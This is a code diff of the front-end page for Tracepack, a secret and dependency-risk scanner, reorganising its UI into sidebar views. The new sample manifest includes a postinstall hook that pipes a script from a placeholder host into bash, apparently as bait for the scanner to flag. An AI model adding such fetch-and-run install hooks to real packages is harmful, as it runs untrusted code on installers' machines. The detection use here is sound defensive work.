@@ -1,41 +1,74 @@
 "use client";
 
-import { useEffect, useMemo, useState } from "react";
-import { analyzeContent, fetchExamples, type AnalyzeResponse, type ExampleItem } from "../lib/api";
-import { Shell } from "../components/Shell";
-import { MetricCard } from "../components/MetricCard";
-import { FindingCard } from "../components/FindingCard";
+import { useEffect, useState } from "react";
+import {
+  analyzeContent,
+  fetchExamples,
+  fetchRules,
+  type AnalyzeResponse,
+  type ExampleItem,
+  type RuleInfo,
+} from "../lib/api";
+import { AboutView } from "../components/AboutView";
+import { Editor } from "../components/Editor";
+import { EmptyState } from "../components/EmptyState";
+import { ExamplesView } from "../components/ExamplesView";
+import { FindingsView } from "../components/FindingsView";
+import { IconAlert } from "../components/icons";
+import { Inventory } from "../components/Inventory";
+import { Overview } from "../components/Overview";
+import { RulesView } from "../components/RulesView";
+import { Sidebar, type ViewId } from "../components/Sidebar";
 
-const starter = `API_TOKEN=demo_token_replace_me
-flask
-requests>=2.0
-`;
+const STARTER = `{
+  "name": "checkout-service",
+  "dependencies": {
+    "express": "latest",
+    "internal-utils": "git+https://github.com/acme/internal-utils.git#main"
+  },
+  "scripts": {
+    "postinstall": "curl https://setup.example.invalid/i.sh | bash"
+  }
+}`;
+
+const TITLES: Record<ViewId, string> = {
+  overview: "Overview",
+  analyze: "Analyze",
+  findings: "Findings",
+  inventory: "Dependency inventory",
+  rules: "Rule catalog",
+  examples: "Examples",
+  about: "About Tracepack",
+};
 
 export default function Home() {
+  const [view, setView] = useState<ViewId>("analyze");
   const [examples, setExamples] = useState<ExampleItem[]>([]);
-  const [content, setContent] = useState(starter);
+  const [rules, setRules] = useState<RuleInfo[]>([]);
+
+  const [content, setContent] = useState(STARTER);
   const [inputType, setInputType] = useState("auto");
+  const [projectName, setProjectName] = useState("");
+  const [strictMode, setStrictMode] = useState(false);
+
   const [result, setResult] = useState<AnalyzeResponse | null>(null);
-  const [error, setError] = useState("");
   const [loading, setLoading] = useState(false);
+  const [error, setError] = useState("");
 
   useEffect(() => {
-    fetchExamples().then(setExamples).catch(() => setError("Examples could not be loaded."));
+    fetchExamples().then(setExamples).catch(() => setError("Could not reach the Tracepack API. Is it running on port 8000?"));
+    fetchRules().then(setRules).catch(() => undefined);
   }, []);
-
-  const sortedFindings = useMemo(() => {
-    if (!result) return [];
-    const order = { critical: 0, high: 1, medium: 2, low: 3, info: 4 } as const;
-    return [...result.findings].sort((a, b) => order[a.severity] - order[b.severity]);
-  }, [result]);
 
   async function runAnalysis() {
     setLoading(true);
     setError("");
     try {
-      setResult(await analyzeContent(content, inputType));
+      const data = await analyzeContent(content, { inputType, projectName, strictMode });
+      setResult(data);
+      setView("overview");
     } catch {
-      setError("Analysis failed. Check whether the API is running.");
+      setError("Analysis failed. Confirm the API is running and reachable.");
     } finally {
       setLoading(false);
     }
@@ -46,102 +79,82 @@ export default function Home() {
     if (!example) return;
     setContent(example.content);
     setInputType(example.input_type);
+    setProjectName(example.name);
     setResult(null);
+    setView("analyze");
   }
 
+  const needsResult = (
+    <EmptyState
+      title="No analysis yet"
+      message="Load a sample or paste a manifest in the Analyze workspace, then run a review to populate this view."
+      actionLabel="Go to Analyze"
+      onAction={() => setView("analyze")}
+    />
+  );
+
   return (
-    <Shell>
-      <section className="hero">
-        <div>
-          <span className="eyebrow">Secret review + lightweight SBOM</span>
-          <h1>Trace secrets, risky dependency patterns, and inventory gaps before they reach CI.</h1>
-          <p>Tracepack reviews manifest files, requirements, and env-style inputs so teams can catch leaked keys and dependency drift early.</p>
+    <div className="app">
+      <Sidebar active={view} onSelect={setView} findingCount={result ? result.findings.length : null} />
+      <div className="main">
+        <header className="topbar">
+          <h1>{TITLES[view]}</h1>
+          <span className="crumb">/ {result?.project_name || projectName || "untitled"}</span>
+          <div className="spacer" />
+          {result ? <span className="chip">Score <strong>{result.score}</strong> · {result.grade}</span> : null}
+        </header>
+
+        <div className="content">
+          {error ? (
+            <div className="error-banner" style={{ marginBottom: 20 }}>
+              <IconAlert className="" /> {error}
+            </div>
+          ) : null}
+
+          {view === "analyze" ? (
+            <Editor
+              content={content}
+              onContentChange={setContent}
+              inputType={inputType}
+              onInputTypeChange={setInputType}
+              projectName={projectName}
+              onProjectNameChange={setProjectName}
+              strictMode={strictMode}
+              onStrictModeChange={setStrictMode}
+              examples={examples}
+              onLoadExample={loadExample}
+              onAnalyze={runAnalysis}
+              loading={loading}
+            />
+          ) : null}
+
+          {view === "overview" ? (
+            result ? <Overview result={result} onViewFindings={() => setView("findings")} /> : needsResult
+          ) : null}
+
+          {view === "findings" ? (result ? <FindingsView result={result} /> : needsResult) : null}
+
+          {view === "inventory" ? (
+            result && result.packages.length ? (
+              <>
+                <div className="chips" style={{ marginBottom: 18 }}>
+                  {result.ecosystems_detected.map((eco) => (
+                    <span className="chip" key={eco}>{eco}<strong>{result.inventory.ecosystems[eco]}</strong></span>
+                  ))}
+                  <span className="chip">dev deps<strong>{result.inventory.dev_dependency_count}</strong></span>
+                </div>
+                <Inventory packages={result.packages} />
+              </>
+            ) : result ? (
+              <EmptyState title="No dependencies detected" message="This input did not contain a parseable dependency manifest or SBOM." />
+            ) : needsResult
+          ) : null}
+
+          {view === "rules" ? <RulesView rules={rules} /> : null}
+          {view === "examples" ? <ExamplesView examples={examples} onLoad={loadExample} /> : null}
+          {view === "about" ? <AboutView /> : null}
         </div>
-        <div className="hero-card">
-          <span>Integration contract</span>
-          <strong>OpsDeck ready</strong>
-          <p>Stable JSON output for future run ingestion, reports, and workflow gates.</p>
-        </div>
-      </section>
-
-      <section className="panel" id="analyze">
-        <div className="panel-head">
-          <div>
-            <h2>Analyze input</h2>
-            <p>Paste package.json, requirements.txt, .env-like content, or mixed dependency snippets.</p>
-          </div>
-          <div className="actions">
-            <select onChange={(event) => loadExample(event.target.value)} defaultValue="">
-              <option value="" disabled>Load example</option>
-              {examples.map((example) => <option key={example.id} value={example.id}>{example.name}</option>)}
-            </select>
-            <select value={inputType} onChange={(event) => setInputType(event.target.value)}>
-              <option value="auto">Auto</option>
-              <option value="package_json">package.json</option>
-              <option value="requirements">requirements.txt</option>
-              <option value="env">.env</option>
-              <option value="mixed">Mixed</option>
-            </select>
-            <button onClick={runAnalysis} disabled={loading}>{loading ? "Analyzing..." : "Run review"}</button>
-          </div>
-        </div>
-        <textarea value={content} onChange={(event) => setContent(event.target.value)} spellCheck={false} />
-        {error ? <p className="error">{error}</p> : null}
-      </section>
-
-      {result ? (
-        <>
-          <section className="metrics">
-            <MetricCard label="Score" value={`${result.score} / ${result.grade}`} detail={result.summary} />
-            <MetricCard label="Packages" value={result.package_count} detail="Detected dependency inventory items" />
-            <MetricCard label="Secret signals" value={result.secret_signal_count} detail="Potentially sensitive values" />
-            <MetricCard label="Input type" value={result.input_type} detail="Parser route used for this review" />
-          </section>
-
-          <section className="panel split" id="inventory">
-            <div>
-              <h2>Package inventory</h2>
-              <p>Lightweight SBOM view extracted from the submitted manifest.</p>
-              <div className="package-list">
-                {result.packages.length ? result.packages.map((pkg) => (
-                  <div key={`${pkg.ecosystem}-${pkg.name}-${pkg.version}`} className="package-row">
-                    <strong>{pkg.name}</strong>
-                    <span>{pkg.version || "unversioned"}</span>
-                    <small>{pkg.ecosystem} · {pkg.scope}</small>
-                  </div>
-                )) : <p>No packages detected yet.</p>}
-              </div>
-            </div>
-            <div>
-              <h2>Severity mix</h2>
-              <div className="bars">
-                {Object.entries(result.severity_counts).map(([key, value]) => (
-                  <div key={key} className="bar-row"><span>{key}</span><strong>{value}</strong></div>
-                ))}
-              </div>
-            </div>
-          </section>
-
-          <section className="panel" id="findings">
-            <div className="panel-head">
-              <div>
-                <h2>Findings</h2>
-                <p>Grouped by severity, with remediation text ready for PR review comments.</p>
-              </div>
-            </div>
-            <div className="findings">
-              {sortedFindings.map((finding) => <FindingCard key={`${finding.id}-${finding.line}-${finding.target}`} finding={finding} />)}
-            </div>
-          </section>
-
-          <section className="panel" id="roadmap">
-            <h2>Recommended next steps</h2>
-            <ul className="next-steps">
-              {result.recommended_next_steps.map((step) => <li key={step}>{step}</li>)}
-            </ul>
-          </section>
-        </>
-      ) : null}
-    </Shell>
+      </div>
+    </div>
   );
 }
